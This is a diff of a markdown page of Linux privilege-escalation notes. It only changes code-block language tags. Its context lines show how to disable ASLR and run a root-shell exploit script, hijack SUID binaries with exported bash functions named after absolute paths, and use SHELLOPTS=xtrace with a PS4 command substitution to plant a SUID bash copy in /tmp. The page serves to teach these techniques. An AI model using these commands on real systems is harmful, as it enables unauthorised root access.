@@ -67,7 +67,7 @@ Proof of Concept with offset finder to get a root shell
 
 Finding this offset is important because not all environments have the same one. A few common ones are included in the `TARGETS` variable in the Python script above. For consistent success on arbitrary systems, you should first _recreate the target environment_ and disable ASLR:
 
-<pre class="language-shell-session" data-title="Recreated environment"><code class="lang-shell-session"><strong>$ echo 0 | sudo tee /proc/sys/kernel/randomize_va_space
+<pre class="language-shellscript" data-title="Recreated environment"><code class="lang-shellscript"><strong>$ echo 0 | sudo tee /proc/sys/kernel/randomize_va_space
 </strong><strong>$ python3 gnu-acme.py
 </strong>...
 found working offset for ld.so '4f536ac1cd2e8806aed8556ea7795c47404de8a9' -> 561
@@ -88,7 +88,7 @@ TARGETS = {
 ```
 {% endcode %}
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ python3 gnu-acme.py
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ python3 gnu-acme.py
 </strong>...
 [i] using stack addr 0x7ffe1010100c
 ...................................................................................
@@ -133,7 +133,7 @@ A few versions of the Sudo Baron Samedit exploit written in Python
 
 Bash is by far the most common shell, and has had a few updates to change certain features. In previous versions of bash, there were some tricks to exploit SUID binaries with functions and environment variables. To check the version of bash use:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ bash --version
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ bash --version
 </strong>GNU bash, version 4.1.5(1)-release (x86_64-pc-linux-gnu)
 </code></pre>
 
@@ -141,7 +141,7 @@ Bash is by far the most common shell, and has had a few updates to change certai
 
 In these older bash versions, it was possible to define a function with the name of a full path to a program. This way, if you would specify the full path to that program, it would instead execute the function you defined with the same name. This makes it possible to overwrite absolute paths like `/usr/sbin/service` ran by SUID binaries, by defining a malicious function with the same name:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ function /usr/sbin/service { /bin/bash -p; }  # Define function to get a shell
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ function /usr/sbin/service { /bin/bash -p; }  # Define function to get a shell
 </strong><strong>$ export -f /usr/sbin/service  # Export function
 </strong><strong>$ ./vulnerable
 </strong># id
@@ -152,7 +152,7 @@ uid=0(root) gid=0(root) groups=0(root),24(cdrom),25(floppy),29(audio),30(dip),44
 
 When bash is in debug mode, it has the `PS4` variable which provides a custom prompt when a command is executed by the program. But the variable can run arbitrary commands with the `$()` command substitution syntax. You can set bash in debug mode with `SHELLOPTS=xtrace`, and then just set the `PS4` variable. Getting a direct shell with `/bin/bash -p` has some weird output, so I recommend just copying /bin/bash to another location and setting the SUID bit on it, so you can later run it for your root shell:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ env -i SHELLOPTS=xtrace PS4='$(cp /bin/bash /tmp/bash; chmod +xs /tmp/bash)' ./vulnerable
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ env -i SHELLOPTS=xtrace PS4='$(cp /bin/bash /tmp/bash; chmod +xs /tmp/bash)' ./vulnerable
 </strong><strong>$ /tmp/bash -p
 </strong># id
 uid=1000(user) gid=1000(user) euid=0(root) egid=0(root) groups=0(root),24(cdrom),25(floppy),29(audio),30(dip),44(video),46(plugdev),1000(user)
